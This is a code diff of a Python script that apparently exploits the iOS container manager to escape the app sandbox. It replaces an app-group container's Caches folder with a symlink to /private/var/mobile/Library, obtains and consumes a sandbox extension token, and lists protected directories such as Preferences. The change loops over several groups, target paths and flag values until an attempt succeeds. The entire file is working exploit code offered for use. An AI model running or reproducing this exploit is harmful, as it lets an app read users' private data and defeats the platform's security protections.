@@ -1,7 +1,12 @@
 import ctypes, os, sys
 
-G = "group.libterm"
-TARGET = "/private/var/mobile/Library"
+GROUPS = ["group.libterm", "group.libtermbin"]
+TARGETS = [
+    "/private/var/mobile/Library",
+    "/private/var/mobile/Library/Caches",
+    "/private/var/mobile/Library/Preferences",
+]
+FLAGS_LIST = [0x8100000000, 0xA300000000]
 
 cm = ctypes.CDLL('/usr/lib/system/libsystem_containermanager.dylib')
 xpc = ctypes.CDLL('/usr/lib/system/libxpc.dylib')
@@ -53,74 +58,58 @@ def tokpath(tok):
         if piece.startswith("/"): return piece
     return None
 
-print("BEFORE: can we list Library?", flush=True)
-try:
-    print("  listdir:", os.listdir(TARGET)[:5], flush=True)
-except Exception as e:
-    print("  ERR:", e, flush=True)
-
-print("\nSTEP0: container", flush=True)
-cont, _ = q(G, 0, 0x900000001)
-print("  container:", cont, flush=True)
-if not cont: sys.exit(1)
-
-lib = cont + "/Library"
-caches = lib + "/Caches"
-bak = caches + ".splork_lib_bak"
-
-print("\nSTEP1: symlink Caches -> %s" % TARGET, flush=True)
-os.makedirs(lib, exist_ok=True)
-if os.path.islink(caches):
-    os.unlink(caches); print("  removed stale symlink", flush=True)
-if os.path.exists(bak):
-    os.rename(bak, bak + "." + str(os.getpid())); print("  stale bak moved", flush=True)
-if not os.path.exists(caches):
-    os.makedirs(caches); print("  fresh Caches", flush=True)
-os.rename(caches, bak); print("  backup ->", bak, flush=True)
-os.symlink(TARGET, caches); print("  symlink ->", TARGET, flush=True)
-
-print("\nSTEP2: query with symlink", flush=True)
-p, tok = q(G, 3, 0x8100000000)
-print("  token path:", p, flush=True)
-print("  token len:", len(tok) if tok else 0, flush=True)
-
-print("\nSTEP3: restore symlink", flush=True)
-if os.path.islink(caches):
-    os.unlink(caches); print("  symlink gone", flush=True)
-os.rename(bak, caches); print("  restored", flush=True)
-
-print("\nSTEP4: consume & test", flush=True)
-if tok:
+def try_target(grp, cont, target, flags):
+    lib = cont + "/Library"
+    caches = lib + "/Caches"
+    bak = caches + ".splork_try"
+    os.makedirs(lib, exist_ok=True)
+    if os.path.islink(caches): os.unlink(caches)
+    if os.path.exists(bak): os.rename(bak, bak + "." + str(os.getpid()))
+    if not os.path.exists(caches): os.makedirs(caches)
+    os.rename(caches, bak)
+    os.symlink(target, caches)
+    p, tok = q(grp, 3, flags)
+    if os.path.islink(caches): os.unlink(caches)
+    os.rename(bak, caches)
     tp = tokpath(tok)
-    print("  tok_path:", tp, flush=True)
-    if tp and tp.startswith(TARGET):
-        h = libc.sandbox_extension_consume(tok.encode() + b"\0")
-        print("  handle:", h, flush=True)
-        if h >= 0:
-            print("\nAFTER: Library access test", flush=True)
-            try:
-                ents = os.listdir(TARGET)
-                print("  listdir OK (%d entries): %s" % (len(ents), ents[:10]), flush=True)
-            except Exception as e:
-                print("  listdir ERR:", e, flush=True)
-            for sub in ["Caches", "Preferences", "Application Support", "SMS", "MobileInstallation"]:
-                p2 = os.path.join(TARGET, sub)
-                try:
-                    st = os.stat(p2)
-                    print("  stat %s -> size=%d ino=%d" % (sub, st.st_size, st.st_ino), flush=True)
-                except Exception as e:
-                    print("  stat %s -> %s" % (sub, e), flush=True)
-            try:
-                pref = os.path.join(TARGET, "Preferences")
-                pref_list = os.listdir(pref)[:5]
-                print("  Preferences sample:", pref_list, flush=True)
-            except Exception as e:
-                print("  Preferences ERR:", e, flush=True)
-            libc.sandbox_extension_release(h)
-            print("  released", flush=True)
-    else:
-        print("  tok_path not under Library", flush=True)
-else:
-    print("  no token", flush=True)
+    return p, tok, tp
 
-print("\n=== DONE ===", flush=True)
+print("=== BEFORE ===", flush=True)
+for t in TARGETS:
+    try:
+        print("  listdir %s -> OK (%d)" % (t, len(os.listdir(t))), flush=True)
+    except Exception as e:
+        print("  listdir %s -> %s" % (t, e), flush=True)
+
+win = False
+for grp in GROUPS:
+    cont, _ = q(grp, 0, 0x900000001)
+    print("\n=== GROUP %s container=%s ===" % (grp, cont), flush=True)
+    if not cont: continue
+    for target in TARGETS:
+        for flags in FLAGS_LIST:
+            p, tok, tp = try_target(grp, cont, target, flags)
+            ok = bool(tp and tp.startswith(target))
+            print("  target=%s flags=0x%x -> tokpath=%s %s" % (
+                target, flags, tp, "MATCH" if ok else ""), flush=True)
+            if ok:
+                win = True
+                h = libc.sandbox_extension_consume(tok.encode() + b"\0")
+                print("    handle:", h, flush=True)
+                if h >= 0:
+                    for probe in ["/private/var/mobile/Library",
+                                  "/private/var/mobile/Library/Caches",
+                                  "/private/var/mobile/Library/Preferences"]:
+                        try:
+                            ents = os.listdir(probe)
+                            print("    listdir OK %s (%d): %s" % (
+                                probe, len(ents), ents[:5]), flush=True)
+                        except Exception as e:
+                            print("    listdir ERR %s -> %s" % (probe, e), flush=True)
+                    libc.sandbox_extension_release(h)
+                    print("    released", flush=True)
+                break
+        if win: break
+    if win: break
+
+print("\n=== DONE win=%s ===" % win, flush=True)
